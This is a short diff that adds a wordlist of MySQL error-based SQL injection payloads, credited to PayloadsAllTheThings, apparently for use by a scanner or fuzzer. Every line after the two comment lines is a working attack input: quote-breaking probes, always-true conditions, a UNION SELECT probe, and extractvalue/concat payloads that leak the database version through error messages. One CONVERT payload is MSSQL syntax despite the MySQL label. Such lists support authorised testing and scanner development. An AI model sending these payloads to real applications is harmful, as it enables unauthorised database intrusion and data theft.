@@ -1,0 +1,12 @@
+# sqli / error_my — MySQL error-based payloads. Provenance:
+# PayloadsAllTheThings SQL-Injection § MySQL-error-based.
+'
+"
+')
+")
+' OR '1'='1
+" OR "1"="1
+' AND 1=CONVERT(int, @@version)--
+' AND 1=0 UNION SELECT NULL--
+' AND extractvalue(1, concat(0x7e, version()))--
+" AND extractvalue(1, concat(0x7e, version()))--
